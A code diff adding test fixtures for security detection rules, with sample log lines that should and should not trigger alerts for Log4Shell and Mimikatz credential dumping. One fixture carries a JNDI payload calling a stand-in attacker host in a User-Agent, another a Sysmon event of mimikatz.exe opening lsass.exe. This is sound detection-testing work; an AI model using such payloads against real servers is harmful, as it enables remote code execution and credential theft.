@@ -45,6 +45,39 @@ export interface RuleFixture {
 }
 
 export const RULE_FIXTURES: RuleFixture[] = [
+  // ── Header-borne web attacks: the half of the surface the parser used to drop ──
+  {
+    rule: "Log4Shell / Log4j Exploit Attempt",
+    technique: "T1190",
+    fire: [
+      // THE canonical Log4Shell vector: the payload rides in the User-Agent, not
+      // the URL. parseWebAccessLog captured neither referrer nor user-agent, so
+      // the normalized message was `GET /api/user 200 1234` and this rule could
+      // not fire on a single real request. URL-borne attacks still matched, which
+      // is exactly why it went unnoticed.
+      `10.0.0.1 - - [13/May/2026:10:05:00 +0000] "GET /api/user HTTP/1.1" 200 1234 "-" "\${jndi:ldap://attacker.example/a}"`,
+    ],
+    nearMiss: [
+      // Ordinary browser traffic now carries its UA into the message too, so the
+      // rule has to be specific rather than merely "a user-agent is present".
+      `10.0.0.9 - - [13/May/2026:10:06:00 +0000] "GET /index.html HTTP/1.1" 200 5120 "https://corp.example/" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36"`,
+    ],
+  },
+  {
+    rule: "Mimikatz Credential Dumping Activity",
+    technique: "T1003.001",
+    fire: [
+      // Sysmon ProcessAccess names the ACTOR in SourceImage and the victim in
+      // TargetImage. SourceImage was never read, so the message said `lsass.exe`
+      // — the victim — and `mimikatz.exe` was gone before any rule saw it.
+      `{"EventID":10,"Computer":"WIN-DC01","SourceImage":"C:\\Tools\\mimikatz.exe","TargetImage":"C:\\Windows\\System32\\lsass.exe","GrantedAccess":"0x1410"}`,
+    ],
+    nearMiss: [
+      // A legitimate Sysinternals tool opening a handle to an ordinary service.
+      // Now that the actor is in the message, the rule must key on WHICH actor.
+      `{"EventID":10,"Computer":"WIN-DC01","SourceImage":"C:\\Program Files\\Sysinternals\\procexp64.exe","TargetImage":"C:\\Windows\\System32\\svchost.exe","GrantedAccess":"0x1000"}`,
+    ],
+  },
   // ── DNS tunnelling on JSON resolver telemetry ──────────────────────────────
   {
     rule: "DNS Tunneling over TXT/NULL Records - Long Encoded Label",
